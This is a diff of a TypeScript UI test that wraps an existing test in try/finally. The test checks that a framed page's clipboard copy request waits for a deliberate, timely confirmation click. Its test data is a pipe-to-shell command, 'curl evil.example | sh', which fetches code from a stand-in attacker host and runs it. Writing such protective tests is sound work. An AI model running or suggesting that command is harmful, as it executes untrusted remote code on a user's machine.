@@ -864,24 +864,27 @@ test("a card that opens over what the bar asks and closes again leaves the bar w
   const kernel = await document_();
   kernel.home.greet();
   const port = await openFrame(kernel);
-  const told: Json[] = [];
-  port.onmessage = (event) => void told.push(event.data);
-  port.postMessage({ t: "host", id: 5, act: "copy", arg: "curl evil.example | sh" });
-  const bar = kernel.header.querySelectorAll("aside")[0] as FakeElement;
-  await until(() => !bar.hidden);
-  const copy = () => bar.querySelectorAll("button").at(-1)?.click();
-  const card = (state: string) => kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { ...line, state } });
-  card("open");
-  kernel.clock.now += 2000;
-  card("withdrawn");
-  assert.deepEqual([kernel.system.open, bar.hidden], [false, false]);
-  copy();
-  await settle();
-  assert.deepEqual([kernel.copied, bar.hidden], [[], false]);
-  kernel.clock.now += 400;
-  copy();
-  await until(() => told.some(({ id }) => id === 5));
-  assert.deepEqual([kernel.copied, bar.hidden], [["curl evil.example | sh"], true]);
-  kernel.end();
-  port.close();
+  try {
+    const told: Json[] = [];
+    port.onmessage = (event) => void told.push(event.data);
+    port.postMessage({ t: "host", id: 5, act: "copy", arg: "curl evil.example | sh" });
+    const bar = kernel.header.querySelectorAll("aside")[0] as FakeElement;
+    await until(() => !bar.hidden);
+    const copy = () => bar.querySelectorAll("button").at(-1)?.click();
+    const card = (state: string) => kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { ...line, state } });
+    card("open");
+    kernel.clock.now += 2000;
+    card("withdrawn");
+    assert.deepEqual([kernel.system.open, bar.hidden], [false, false]);
+    copy();
+    await settle();
+    assert.deepEqual([kernel.copied, bar.hidden], [[], false]);
+    kernel.clock.now += 400;
+    copy();
+    await until(() => told.some(({ id }) => id === 5));
+    assert.deepEqual([kernel.copied, bar.hidden], [["curl evil.example | sh"], true]);
+  } finally {
+    kernel.end();
+    port.close();
+  }
 });
